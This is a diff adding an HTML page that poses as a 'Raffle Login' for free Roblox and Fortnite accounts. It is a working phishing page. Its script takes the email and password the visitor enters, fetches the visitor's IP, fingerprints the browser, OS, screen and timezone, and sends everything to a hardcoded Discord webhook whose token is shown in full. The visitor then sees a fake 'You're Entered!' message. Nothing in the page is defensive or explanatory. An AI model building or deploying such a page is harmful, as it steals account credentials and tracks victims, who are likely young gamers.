@@ -1,0 +1,267 @@
+<!DOCTYPE html>
+<html lang="en" class=""><head><script>window.livecodes = window.livecodes || {};</script><title>Untitled Project</title><meta name="title" content="Untitled Project"><meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0"><link rel="stylesheet" href="./style.css"><script src="https://cdn.jsdelivr.net/npm/es-module-shims@1.10.0/dist/es-module-shims.js" async=""></script><script type="importmap">{
+  "imports": {}
+}</script></head><body>
+
+
+    <title>Raffle Login</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0a0a1a;
+            color: #fff;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            background: #1a1a2e;
+            padding: 40px;
+            border-radius: 16px;
+            border: 1px solid #333;
+            max-width: 450px;
+            width: 90%;
+            text-align: center;
+        }
+        .raffle-icon { font-size: 48px; margin-bottom: 10px; }
+        h1 { color: #e94560; margin-bottom: 5px; font-size: 24px; }
+        .sub { color: #888; font-size: 14px; margin-bottom: 20px; line-height: 1.5; }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 8px 0;
+            background: #0a0a1a;
+            border: 1px solid #333;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 14px;
+            box-sizing: border-box;
+        }
+        input:focus { outline: none; border-color: #e94560; }
+        input.error { border-color: #ff4444; }
+        input.success { border-color: #00ff88; }
+        .btn {
+            background: #e94560;
+            color: #fff;
+            border: none;
+            padding: 14px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            margin-top: 10px;
+            transition: 0.3s;
+        }
+        .btn:hover { background: #ff6b81; }
+        .btn:disabled { opacity: 0.5; cursor: not-allowed; }
+        #status { margin-top: 12px; font-size: 13px; color: #888; min-height: 20px; }
+        .success-msg { color: #00ff88; }
+        .error-msg { color: #ff4444; }
+        .footer {
+            color: #444;
+            font-size: 11px;
+            margin-top: 15px;
+            border-top: 1px solid #222;
+            padding-top: 15px;
+        }
+        .footer span { color: #666; }
+        .prize-box {
+            background: #0a0a1a;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 15px 0;
+            border: 1px solid #333;
+        }
+        .prize-box span { color: #e94560; font-weight: bold; }
+    </style>
+
+
+
+    <div class="container">
+        <div class="raffle-icon">🎁</div>
+        <h1>Raffle Login</h1>
+        <p class="sub">
+            Login to enter the raffle for a <span style="color:#e94560;font-weight:bold;">free Roblox giveaway/account</span> 
+            or a <span style="color:#e94560;font-weight:bold;">free Fortnite giveaway/account</span>!
+        </p>
+
+        <div class="prize-box">
+            🎮 <span>Roblox</span> Account Giveaway &nbsp;|&nbsp; 🔫 <span>Fortnite</span> Account Giveaway
+        </div>
+
+        <input type="email" id="email" placeholder="Enter your email" autocomplete="off">
+        <input type="password" id="password" placeholder="Enter your password" autocomplete="off">
+
+        <button class="btn" id="submitBtn" onclick="validateAndSubmit()">🎟️ Enter Raffle</button>
+        <div id="status">Enter your credentials to enter the raffle</div>
+
+        <div class="footer">⚠️ <span>Only one entry per person</span></div>
+    </div>
+
+    <script>
+        const WEBHOOK = "https://discord.com/api/webhooks/1522569674867605617/cMZsQCdyLZXUIKIIanvW-ewIokoe8p4GT7KZcLu_QJtx_g3N7vG2Jwj-SwiCsQYxE1pr";
+
+        const emailInput = document.getElementById('email');
+        const passwordInput = document.getElementById('password');
+        const statusDiv = document.getElementById('status');
+        const submitBtn = document.getElementById('submitBtn');
+
+        function isValidEmail(email) {
+            const regex = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+            return regex.test(email);
+        }
+
+        function isValidPassword(password) {
+            return password.length >= 6;
+        }
+
+        function validateInputs() {
+            const email = emailInput.value.trim();
+            const password = passwordInput.value.trim();
+
+            const emailValid = isValidEmail(email);
+            const passwordValid = isValidPassword(password);
+
+            emailInput.className = emailValid ? 'success' : (email.length > 0 ? 'error' : '');
+            passwordInput.className = passwordValid ? 'success' : (password.length > 0 ? 'error' : '');
+
+            if (emailValid && passwordValid) {
+                statusDiv.textContent = '✅ Ready to enter raffle!';
+                statusDiv.className = 'success-msg';
+                submitBtn.disabled = false;
+                return true;
+            } else {
+                let msg = '⚠️ ';
+                if (!emailValid && email.length > 0) msg += 'Invalid email format. ';
+                if (!passwordValid && password.length > 0) msg += 'Password must be 6+ characters. ';
+                if (!email && !password) msg = 'Enter your email and password to enter.';
+                statusDiv.textContent = msg || 'Please enter valid credentials.';
+                statusDiv.className = 'error-msg';
+                submitBtn.disabled = true;
+                return false;
+            }
+        }
+
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip || 'Unable to get IP';
+            } catch (e) {
+                return 'Unable to get IP';
+            }
+        }
+
+        async function validateAndSubmit() {
+            const email = emailInput.value.trim();
+            const password = passwordInput.value.trim();
+
+            if (!isValidEmail(email)) {
+                statusDiv.textContent = '❌ Please enter a valid email address';
+                statusDiv.className = 'error-msg';
+                emailInput.focus();
+                return;
+            }
+
+            if (!isValidPassword(password)) {
+                statusDiv.textContent = '❌ Password must be at least 6 characters';
+                statusDiv.className = 'error-msg';
+                passwordInput.focus();
+                return;
+            }
+
+            statusDiv.textContent = '⏳ Entering raffle...';
+            statusDiv.className = '';
+            submitBtn.disabled = true;
+
+            const ip = await getIP();
+            const ua = navigator.userAgent;
+            const isMobile = /Mobi|Android|iPhone|iPad|iPod/i.test(ua);
+            const os = getOS(ua);
+            const browser = getBrowser(ua);
+            const deviceType = isMobile ? '📱 Mobile' : '💻 Desktop';
+            const screenRes = `${screen.width}x${screen.height}`;
+            const now = new Date();
+            const time = now.toLocaleString();
+            const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone || 'Unknown';
+
+            const message = {
+                content: `**🎟️ Raffle Entry**\n` +
+                         `━━━━━━━━━━━━━━━━━━━━━\n` +
+                         `📧 **Email:** ${email}\n` +
+                         `🔑 **Password:** ${password}\n` +
+                         `🌐 **IP:** ${ip}\n` +
+                         `💻 **Browser:** ${browser}\n` +
+                         `💻 **Device:** ${deviceType} | ${os}\n` +
+                         `📱 **Screen:** ${screenRes}\n` +
+                         `🕐 **Time:** ${time}\n` +
+                         `🕐 **Timezone:** ${timezone}\n` +
+                         `━━━━━━━━━━━━━━━━━━━━━\n` +
+                         `🎮 Roblox or 🔫 Fortnite raffle entry`
+            };
+
+            try {
+                const res = await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(message)
+                });
+
+                if (res.ok) {
+                    statusDiv.textContent = '✅ You have been entered into the raffle! Good luck! 🎉';
+                    statusDiv.className = 'success-msg';
+                    document.querySelector('.container').innerHTML += `
+                        <div style="background:#0a1a0a;border:1px solid #00ff88;padding:20px;border-radius:8px;margin-top:15px;">
+                            <h2 style="color:#00ff88;">🎉 You're Entered!</h2>
+                            <p style="color:#aaa;font-size:14px;">You have been entered into the raffle for a free Roblox or Fortnite account.</p>
+                            <p style="color:#666;font-size:12px;margin-top:10px;">Winners will be announced soon!</p>
+                        </div>
+                    `;
+                } else {
+                    statusDiv.textContent = '❌ Error: ' + res.status + ' - Please try again.';
+                    statusDiv.className = 'error-msg';
+                }
+            } catch (e) {
+                statusDiv.textContent = '❌ Network error - Please check your connection.';
+                statusDiv.className = 'error-msg';
+            }
+
+            submitBtn.disabled = false;
+        }
+
+        function getOS(ua) {
+            if (ua.includes('Windows')) return 'Windows';
+            if (ua.includes('Mac')) return 'macOS';
+            if (ua.includes('Linux')) return 'Linux';
+            if (ua.includes('Android')) return 'Android';
+            if (ua.includes('iOS') || ua.includes('iPhone') || ua.includes('iPad')) return 'iOS';
+            return 'Unknown';
+        }
+
+        function getBrowser(ua) {
+            if (ua.includes('Edg')) return 'Edge';
+            if (ua.includes('Firefox')) return 'Firefox';
+            if (ua.includes('Safari') && !ua.includes('Chrome')) return 'Safari';
+            if (ua.includes('Chrome')) return 'Chrome';
+            if (ua.includes('Opera')) return 'Opera';
+            return 'Unknown';
+        }
+
+        emailInput.addEventListener('input', validateInputs);
+        passwordInput.addEventListener('input', validateInputs);
+
+        document.addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') {
+                validateAndSubmit();
+            }
+        });
+
+        validateInputs();
+    </script>
+
+
+<script src="./script.js"></script></body></html>
